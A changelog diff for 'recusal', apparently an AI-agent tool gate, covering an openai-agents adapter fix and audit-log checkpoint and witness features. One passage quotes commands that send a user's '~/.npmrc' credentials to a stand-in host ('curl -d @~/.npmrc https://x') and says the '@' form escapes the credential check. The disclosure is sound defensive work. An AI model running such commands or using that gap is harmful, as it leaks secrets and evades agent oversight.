@@ -42,6 +42,76 @@ adapter is a separate distribution on PyPI under its own version and tag.
 
 ### Fixed
 
+- **`recusal-openai-agents` 0.2.10: agent tools are gated beside `openai-agents` 0.27.0 again;
+  0.2.9 refused every one of them there.** A PATCH release of the adapter: no rule, no reason
+  and no requirement changes (`recusal>=0.19.0`, `openai-agents>=0.24.0`). Found by the weekly
+  run against the newest releases on 2026-12-15, six days after 0.27.0 was published
+  (2026-12-09). Not released until its tag says so.
+  - **What broke.** From 0.27.0, `Agent.as_tool` writes an async context manager of the SDK's
+    own (`agents.run_internal.guardrails.agent_tool_input_guardrails`) as a decorator on the
+    function that validates an agent tool's arguments and runs the sub-agent. The tool's
+    invocation function is then the standard library's wrapper
+    (`contextlib.AsyncContextDecorator`), and the adapter the SDK validates with sits in the
+    closure of the function that wrapper awaits. The gate read the invocation function's own
+    closure, found no adapter, and refused each agent tool when the agent was built:
+    `Recusal cannot gate agent tool '<tool>': its invoker does not expose the adapter the SDK
+    validates an agent tool's arguments with`. It failed closed: no tool ran unjudged, and no
+    gated agent with a tool made by `agent.as_tool(...)` could be built. Function tools were
+    not affected, and `openai-agents` 0.24.0 to 0.26.2 were not affected.
+    `recusal-openai-agents-mcp` was affected for an agent that has an agent tool, and needs
+    no release of its own: it calls this package's gate.
+  - **The fix.** `_agent_tool_adapter` steps through that wrapper to the function it awaits
+    (`_agent_tool_adapter_holder`), and reads the adapter there. A wrapper is stepped through
+    only where its code is the standard library's own, found by identity in
+    `contextlib.AsyncContextDecorator.__call__` and never by name: that code enters the
+    manager and awaits the function with the arguments it was given, unchanged. At most four
+    such wrappers are read; the SDK writes one.
+  - **What stays refused**, each held by a test: a `functools.wraps` wrapper of another
+    function around the SDK's, a wrapper that only looks like the standard library's (the
+    same name, the same closure), a context manager that is not async, the SDK's kind of
+    wrapper around a function that holds no adapter, around what is not a function or around
+    a wrapper of another function, a value named like the adapter that is not one, and more
+    than four wrappers.
+  - **Tests.** `TestTheSdksOwnScopeAroundAnAgentTool` in `tests/test_openai_agents_gate.py`
+    (17 cases) holds, on whichever SDK is installed: the adapter of an agent tool is read,
+    with and without a `parameters` model; the accepted shape of 0.27.0, built by hand so
+    that the pull request lane on 0.24.0 holds it too, at one, two and four wrappers, and the
+    plain shape of 0.24.0 to 0.26 beside it; each refused shape above, refused by
+    `gate_tools` as well; and a gated run, by `Runner.run` and `Runner.run_streamed`, hands
+    the parent's policy the converted values the sub-agent is given and never starts the
+    sub-agent for a refused call, beside an ungated control that does start it.
+    `tests/test_compat_openai_agents.py` pins both places the adapter is held, with the
+    SDK's context manager by module and name, so a third place in a later release fails
+    there first. Each of seven ways of weakening the fix (the step removed, a wrapper known
+    by its name or by its closure and not by its code, no bound on the wrappers, one wrapper
+    fewer, any value accepted as the adapter, a wrapper that is not async stepped through)
+    fails a test, on 0.24.0 and on 0.27.0.
+  - **What was run**, on Windows, Python 3.12.5, the nine test files of the pull request
+    lane (`tests/test_openai_agents_gate.py`, `tests/test_openai_agents_audit.py`,
+    `tests/test_openai_agents_mcp_gate.py`, `tests/test_openai_agents_mcp_audit.py`, the two
+    surface probes, `tests/test_adapter_conformance.py`,
+    `tests/test_reading_conformance_openai_agents.py` and
+    `tests/test_differential_openai_agents.py`), twice each:
+    - `openai-agents` 0.24.0 with `openai` 3.49.0, installed from the hash lock:
+      1914 passed, 144 skipped, both times;
+    - `openai-agents` 0.27.0 with `openai` 3.69.1: 1914 passed, 144 skipped, both times.
+      With the gate of 0.2.9, the
+      weekly run on Linux counted 68 failed and 1829 passed on Python 3.12 and on Python
+      3.10 (122 of the failures by name in `tests/test_openai_agents_gate.py`, 6 each in
+      the audit file and the MCP gate file, 2 in the surface probe, over the two jobs).
+
+    Python 3.10 was not run on the machine the fix was written on; the pull request lane
+    runs it.
+  - **The adapter boundary lock has four entries more.** `_agent_tool_adapter_holder` reads
+    `__code__` and the closure of the SDK's invocation function, and
+    `_ASYNC_DECORATOR_CODE` reads the code of the standard library's wrapper: objects of the
+    SDK's and of Python's, never the tool's. `tests/test_adapter_boundary.py` lists them
+    under `FRAMEWORK`, each pinned by the hash of the function as it is.
+  - **The tested versions do not move.** Every pull request still installs exactly
+    `openai-agents==0.24.0`, which is also the minimum the package declares; 0.27.0 is run
+    by the weekly lane, and can be taken into a hash lock from 2026-12-16, when it is a week
+    old (`tools/lock.py`).
+
 - **`recusal-langgraph` 0.3.1 and `recusal-google-adk` 0.2.5: a refusal no longer repeats a long
   tool name the model made up.** A call to a tool the application does not have was refused, and
   nothing ran, but the name was held whole, at any length, in the reason and on the audit log. A
@@ -2139,6 +2209,154 @@ build; cmake ..`.
 **Tested**
 
 @@TESTED@@
+
+## [0.23.0] - 2026-12-14
+
+A MINOR release of the kernel, in Beta. It adds a check that someone other than the operator
+can run on an audit log: `recusal audit check LOG` reads the log once, against a checkpoint
+you supply, and gives two results, never one: how far the history is verified, and, for a call,
+what that verified part shows. A checkpoint is a `COUNT:HASH` you supply, or a C2SP checkpoint
+(the signed-note form transparency logs use: the log's origin, its size and a Merkle root)
+that the log signs with ML-DSA-44, with Ed25519 as an opt-in second line, and that a witness
+you run cosigns. `recusal key generate` makes the keys, and a reference witness and a step
+that delivers each checkpoint to it are in the package, for one process. Built and tested: 25
+new test files with 900 tests; among them the operator's attempts against a witness you run
+(26 tests), run again against a wheel that a test builds and installs, which a CI job of its
+own runs on Linux, macOS and Windows with a skip counted as a failure; and a proof vector
+anyone can check by hand (`examples/proof-vector`), which 13 tests run. The kernel still has
+no runtime dependencies and supports Python 3.9: signing, and checking a signature, need
+`pip install "recusal[witness]"` (`cryptography` 48.0.0 or later). **Existing projects:**
+nothing to repair. What the gates refuse and let through does not change; `recusal init`
+writes the cleanup grant as it writes its other files (below). The plugin's vendored copy is
+regenerated. Each adapter stays on its own version.
+
+New in 0.23, and in Beta: `recusal audit check` (its output, its JSON keys and its exit
+codes), `recusal key generate`, and the reference witness and delivery modules
+(`recusal.witness`, `recusal.deliver`, `recusal.tlog_witness`, `recusal.tlog_deliver`) are
+outside the frozen list in [STABILITY.md](STABILITY.md#what-is-frozen) until a release says
+otherwise.
+
+### Added
+
+- **`recusal audit check LOG`: a log checked against a checkpoint you supply.** Give it as
+  `--checkpoint COUNT:HASH` (a count of entries and the last entry's hash) or
+  `--checkpoint-file FILE` (a C2SP checkpoint, alone or as a signed note). The history is
+  `VERIFIED` as far as the checkpoint covers, or `SHORT OF CHECKPOINT`, `CONFLICT`, `BROKEN`
+  or `SIGNATURE FAILED`; entries after the checkpoint are named as unwitnessed, never
+  verified, and a checkpoint of no entries beside a log that holds some says `NOTHING
+  COVERED`. Beside it the command names what is known of who made the checkpoint:
+  `as_given`, `not_checked`, `authenticated` (its log's signature verifies under a key you
+  gave with `--key`), `witnessed` (that, and every witness you required with `--witness`
+  cosigned it under the key you gave), `witness_missing` or `signature_failed`. Where a
+  witness you required did not confirm the checkpoint, the first line leads with `NOT
+  WITNESSED` or `SIGNATURE FAILED`, the history says `MATCHES CHECKPOINT`, never `VERIFIED`,
+  and no call is allowed or refused. `--call HASH` reports one call as of the checkpoint.
+  `--max-age` sets a freshness limit you choose (there is no default), dated by the
+  cosignatures of the witnesses you required where you required one; past it, or with a
+  signed time ahead of this computer's clock, the first line says `OVERDUE`, exit 2.
+  `--origin` refuses a checkpoint of another deployment. `--json` writes the result with its
+  `headline`, the bytes read (their SHA-256 and size) and the checkpoint's age; `--html FILE`
+  writes one offline page from that result, with no script, image or link. Exit 0 verified,
+  or `NOTHING COVERED` (it exits as a history that verified); 1 short, a conflict, broken or a
+  signature failed; 2 not established (a signed checkpoint
+  whose log signature was not checked, a witness missing, overdue), or nothing it can check
+  (a `COUNT:HASH` that is not one, a key it cannot use); 3 a call provisional or not
+  established. The reference is
+  [docs/CLI.md](docs/CLI.md#audit-check).
+
+  **Limits:**
+  - **Exit 0 with `VERIFIED` does not mean a witness of yours saw the history.** Beside an
+    `as_given` checkpoint (a `COUNT:HASH`, or a C2SP checkpoint with no signature) or an
+    `authenticated` one (its log's signature verifies under a key you gave, and no witness
+    was required), the history reads `VERIFIED` and the command exits 0. Only `witnessed`,
+    with `--witness` and that witness's key, says a witness of yours cosigned it. Read the
+    qualifier after the semicolon: `checkpoint as_given (checked against a checkpoint you
+    supplied; it carries no signature, so nothing shows who made it)`, and for
+    `authenticated`, `with no witness required (--witness), so nothing shows a witness of
+    yours saw it`.
+  - What the check cannot show: a record the operator never writes; records written, then
+    held back from your witness and left out of the log handed over (a fresh cosignature
+    shows your witness was asked recently, not that it was shown everything); an entry
+    written false when it is appended, then delivered; a witness that colludes with the
+    operator, or cosigns again from a state that holds nothing of the log; a witness key the
+    operator gave you rather than one you obtained yourself; whether a newer checkpoint
+    exists. [docs/CLI.md](docs/CLI.md#when-the-operator-is-the-one-you-check) gives each
+    attempt with what the command shows.
+  - The age is read from this computer's clock, with no allowance: a signed time ahead of it
+    is `overdue` under a limit.
+- **`recusal key generate NAME --out FILE`**: a new signing key in a new file, ML-DSA-44 by
+  default, or Ed25519 for a log's opt-in second line, in the layout of Go's note package
+  (`golang.org/x/mod/sumdb/note`), with its verifier key printed. A file that exists is never
+  written over. On POSIX the file is owner-only (0600); on Windows it takes its folder's
+  access list, which recusal neither sets nor checks, and the command says so.
+- **The modules behind it.** `recusal.tlog`: a Merkle tree beside the hash chain, over the
+  same entries, in the shape RFC 6962 and RFC 9162 give, with inclusion and consistency
+  proofs, and the C2SP checkpoint and `add-checkpoint` texts. `recusal.checkpoint`:
+  `check_log`, the one result the command prints, and `verify_through` and `disposition` for
+  a `COUNT:HASH`. `recusal.tlog_witness`: `TreeWitness`, a reference C2SP witness that
+  cosigns a tree head only where it extends the last one it cosigned, answers 400, 403, 404,
+  409 or 422 as tlog-witness gives them, and keeps each refusal it makes after the origin and
+  the log's signature check out. `recusal.tlog_deliver`:
+  `deliver_checkpoint`, `deliver_and_record` and `keep_delivering`, which send a log's tree
+  head and a consistency proof to a witness outside the append path, and resume from the
+  witness's answer after a restart. `recusal.witness` and `recusal.deliver`: a witness that
+  signs a chain checkpoint only for submitted entries that extend the history it accepted,
+  and the step that submits them; it sees the entries' bodies. The witnesses and delivery
+  are references for one process: two processes sharing a witness's store folder are not
+  serialized, and no client for a witness across the network is included.
+- **The `witness` extra**: `pip install "recusal[witness]"` installs `cryptography` 48.0.0 or
+  later, whose own wheels carry ML-DSA-44. `recusal/_signing.py` is the one module that
+  imports it, inside its functions, so `import recusal` needs the standard library alone.
+- **Examples.** `examples/proof-vector`: a log, two checkpoints and the keys to check them,
+  with what each of three commands prints, and `sign_your_own.py` to sign one with keys of
+  your own. `examples/disputed_call_demo.py`: one disputed call, from the hook to the
+  customer's check. `examples/audit_check_html_demo.py` writes three pages from a synthetic
+  log.
+
+### Changed
+
+- **`recusal init` writes the cleanup grant in your home settings file through the package's
+  one atomic write**, the one its other files already used. A `.recusal.json` that is a link
+  is now written through, not replaced by a file. A new one is owner-only (0600) on POSIX, as
+  before; one that exists now keeps its mode, where 0.22.2 left it owner-only too. A read-only
+  one is refused (`recusal init: cleanup not written: ... is read-only`, exit 1). The check
+  that the file did not change while the grant was being added is as before.
+- **What the docs say.** `SECURITY.md` states the limit above, what the check cannot show,
+  and `audit check` beside the audit log's other anchors; `docs/CLI.md` has the command's
+  reference, and states the limit beside its exit codes. `SECURITY.md` also says where a
+  checkpoint's signatures are made and checked (`recusal/_signing.py`, with the witness
+  extra); that where the home `.recusal.json` is a link to a file under another name, the
+  gate protects the name, not the target, and the grant now writes through the link; and,
+  among what the credential check does not read, a store named only where its path begins
+  at the home folder when the path follows `@` in a word: seen for `.npmrc` (`curl -d
+  @~/.npmrc https://x`), while `cat ~/.npmrc` and `curl -T ~/.npmrc https://x` are refused.
+  0.22.2 reads these lines the same way. `STABILITY.md` says what is new in 0.23 and
+  outside the frozen list.
+
+### Tested
+
+- 25 new test files, 900 tests. `tests/test_operator_boundary.py` (26 tests) runs each attempt
+  an operator can make against `audit check LOG --checkpoint-file FILE --key LOG-KEY --witness
+  WITNESS-KEY`, with ML-DSA-44 keys and the reference witness.
+  `tests/test_operator_boundary_installed.py` builds a wheel from the checkout, installs it
+  with the witness extra in a new virtual environment, and runs those 26 tests there, with
+  recusal imported from the install and from nowhere else; with
+  `RECUSAL_REQUIRE_INSTALLED_WHEEL=1` a wheel it cannot build or install fails it, where it
+  is otherwise skipped. The `operator-boundary-installed` CI job runs it so, on
+  `ubuntu-latest`, `macos-latest` and `windows-latest`.
+- Signatures are held to answers made outside this code: the signed-note specification's own
+  example key and note; Go's documented example Ed25519 key, which gives its documented
+  verifier key, and a key file recusal writes is the line Go's code builds from the same seed
+  (for ML-DSA-44 the key file is tested by layout only); and notes recorded in a trial before
+  this build (`tests/fixtures/tlog_spike_*`), which omniwitness, the Go reference witness,
+  cosigned with its Ed25519 and ML-DSA-44 keys. No witness software but the reference one is
+  run by the tests.
+- `tests/test_proof_vector.py` (13 tests) runs the three commands of
+  `examples/proof-vector/README.md` at the clock its `expected/` folder was made at, and
+  compares what they print.
+- The fixes made while this release's build was reviewed and tested, and the test of the
+  README's note, were each tested against copies of the source broken on purpose: 74
+  breaks, and each fails a test written for it.
 
 ## [0.22.2] - 2026-12-14
 
